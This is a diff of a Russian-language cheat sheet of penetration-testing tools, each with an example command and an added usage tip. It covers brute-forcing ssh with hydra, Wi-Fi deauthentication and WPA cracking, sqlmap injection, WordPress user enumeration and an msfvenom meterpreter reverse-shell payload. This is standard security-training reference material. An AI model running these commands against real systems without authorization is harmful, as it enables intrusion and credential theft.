@@ -1,33 +1,33 @@
-ping|Проверка доступности узла (ICMP)|ping -c 4 8.8.8.8
-whois|Данные о владельце домена/IP|whois example.com
-dig|Запросы DNS-записей|dig any example.com
-host|Простой DNS-запрос|host example.com
-dnsrecon|Сбор DNS-записей и поддоменов|dnsrecon -d example.com
-traceroute|Маршрут пакетов до цели|traceroute -m 20 example.com
-nmap|Сканер портов, служб и ОС|nmap -sV 192.168.1.1
-whatweb|Определение веб-стека сайта|whatweb https://example.com
-theHarvester|Сбор e-mail и поддоменов|theHarvester -d example.com -b all
-curl|Работа с HTTP-запросами|curl -I https://example.com
-httpx|Информация об HTTP-сервисах|httpx -u https://example.com
-nikto|Скан уязвимостей веб-сервера|nikto -h https://example.com
-gobuster|Перебор директорий и vhost|gobuster dir -u http://site/ -w wordlist.txt
-dirb|Перебор веб-директорий|dirb http://example.com
-sqlmap|Автотест SQL-инъекций|sqlmap -u "http://x/?id=1" --batch
-wpscan|Аудит WordPress|wpscan --url http://example.com
-nuclei|Шаблонный скан уязвимостей|nuclei -u http://example.com
-hashcat|Взлом хешей (GPU, быстрый)|hashcat -m 0 hash.txt wordlist.txt
-john|Взлом хешей (CPU, автоопределение)|john hash.txt
-hydra|Сетевой перебор паролей|hydra -l admin -P pass.txt IP ssh
-crunch|Генерация словарей|crunch 4 8 abc -o out.txt
-cewl|Словарь паролей из текста сайта|cewl -m 4 https://example.com
-zip2john|Извлечение хеша из ZIP-архива|zip2john archive.zip
-iwconfig|Список беспроводных интерфейсов|iwconfig
-airmon-ng|Включение/выключение режима монитора|airmon-ng start wlan0
-airodump-ng|Захват и анализ Wi-Fi сетей|airodump-ng wlan0mon
-aireplay-ng|Атаки на Wi-Fi (деаутентификация)|aireplay-ng -0 3 -a BSSID wlan0mon
-aircrack-ng|Взлом WPA/WEP из захвата|aircrack-ng -w wordlist.txt capture.cap
-wifite|Автоматический аудит Wi-Fi|wifite
-searchsploit|Поиск готовых эксплойтов|searchsploit apache 2.4.49
-msfconsole|Metasploit Framework (интерактив)|msfconsole
-msfvenom|Генерация payload'ов|msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=x LPORT=y -f exe
-setoolkit|Social Engineering Toolkit (интерактив)|setoolkit
+ping|Проверка доступности узла (ICMP)|ping -c 4 8.8.8.8|Если не пингуется, а ICMP закрыт — порты всё равно могут быть открыты.
+whois|Данные о владельце домена/IP|whois example.com|Полезно сразу после разведки DNS: показывает регистратора и контакты.
+dig|Запросы DNS-записей|dig any example.com|`dig axfr` проверяет, не настроен ли zone transfer — частый недочёт.
+host|Простой DNS-запрос|host example.com|Быстрая проверка A/AAAA-записей без установки dig.
+dnsrecon|Сбор DNS-записей и поддоменов|dnsrecon -d example.com|Запускать до web-тестов: поддомены = больше целей.
+traceroute|Маршрут пакетов до цели|traceroute -m 20 example.com|Помогает понять, где теряется пакет (фильтр, NAT).
+nmap|Сканер портов, служб и ОС|nmap -sV 192.168.1.1|`-sV` - версии; `-A` - всё; SYN-скан (`-sS`) требует root.
+whatweb|Определение веб-стека сайта|whatweb https://example.com|Быстро показывает CMS и версии — сразу видно, что пробовать.
+theHarvester|Сбор e-mail и поддоменов|theHarvester -d example.com -b all|Собранные e-mail потом можно использовать в hydra/переборе.
+curl|Работа с HTTP-запросами|curl -I https://example.com|Посмотрите заголовки: сервер, Set-Cookie, местоположение.
+httpx|Информация об HTTP-сервисах|httpx -u https://example.com|Прокачивает список URL: статусы, title, технологии.
+nikto|Скан уязвимостей веб-сервера|nikto -h https://example.com|Много ложных срабатываний — проверяйте вручную ключевое.
+gobuster|Перебор директорий и vhost|gobuster dir -u http://site/ -w wordlist.txt|Берите словарь dirbuster medium; vhost-режим - `vhost`.
+dirb|Перебор веб-директорий|dirb http://example.com|Медленнее gobuster, но не требует настройки словаря.
+sqlmap|Автотест SQL-инъекций|sqlmap -u "http://x/?id=1" --batch|Цель ВСЕГДА с параметром (?id=1). `--batch` = без вопросов.
+wpscan|Аудит WordPress|wpscan --url http://example.com|`--enumerate u` вытянет логины пользователей WP.
+nuclei|Шаблонный скан уязвимостей|nuclei -u http://example.com|Свежие шаблоны: `nuclei -update-templates`.
+hashcat|Взлом хешей (GPU, быстрый)|hashcat -m 0 hash.txt wordlist.txt|`-m 0` = MD5, `-m 1000` = NTLM. Виртуалка = медленно, зато работает.
+john|Взлом хешей (CPU, автоопределение)|john hash.txt|Умеет сам определять тип. `john --show hash.txt` покажет результат.
+hydra|Сетевой перебор паролей|hydra -l admin -P pass.txt IP ssh|Сервисы: ssh, ftp, http-post-form, pop3. Аккуратно с блокировками.
+crunch|Генерация словарей|crunch 4 8 abc -o out.txt|Потом слово в hashcat/john. Диски заполняются быстро!
+cewl|Словарь паролей из текста сайта|cewl -m 4 https://example.com|Слова из сайта цели — частый пароль у админов.
+zip2john|Извлечение хеша из ZIP-архива|zip2john archive.zip|Результат киньте в john и сразу же.
+iwconfig|Список беспроводных интерфейсов|iwconfig|Показывает, есть ли Wi-Fi адаптер и в каком он режиме.
+airmon-ng|Включение/выключение режима монитора|airmon-ng start wlan0|Только с root. Проверка: `iwconfig` - появится wlan0mon.
+airodump-ng|Захват и анализ Wi-Fi сетей|airodump-ng wlan0mon|Ищите сети с WEP/WPA и запоминайте BSSID и канал.
+aireplay-ng|Атаки на Wi-Fi (деаутентификация)|aireplay-ng -0 3 -a BSSID wlan0mon|Применяется для сбора handshake. Не на чужие сети!
+aircrack-ng|Взлом WPA/WEP из захвата|aircrack-ng -w wordlist.txt capture.cap|Нужен handshake и достаточно длинный словарь.
+wifite|Автоматический аудит Wi-Fi|wifite|Делает всё сам: handshake, словарь, взлом. На свой роутер.
+searchsploit|Поиск готовых эксплойтов|searchsploit apache 2.4.49|Версия ПО из nmap/whatweb → ищем эксплойт. `-m` копирует в папку.
+msfconsole|Metasploit Framework (интерактив)|msfconsole|Команды: `search`, `use`, `show options`, `exploit`. Выход - `exit`.
+msfvenom|Генерация payload'ов|msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=x LPORT=y -f exe|LHOST = ВАШ ip. Не запускать на чужих машинах.
+setoolkit|Social Engineering Toolkit (интерактив)|setoolkit|Только в рамках авторизованных тестов.
